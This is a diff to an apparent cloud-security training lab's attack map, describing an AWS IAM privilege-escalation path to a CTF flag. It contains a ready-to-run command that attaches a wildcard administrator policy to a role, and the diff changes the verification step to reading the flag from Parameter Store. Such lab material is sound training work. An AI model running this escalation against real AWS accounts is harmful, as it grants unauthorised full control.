@@ -69,7 +69,7 @@ attackMap:
         - description: "Add an inline administrator policy to the role"
           command: "aws iam put-role-policy --role-name pl-prod-iam-005-to-admin-starting-role --policy-name escalation-policy --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}'"
         - description: "Verify administrator access"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-005-to-admin --query 'Parameter.Value' --output text"
 
     - from: starting-role
       to: ctf-flag
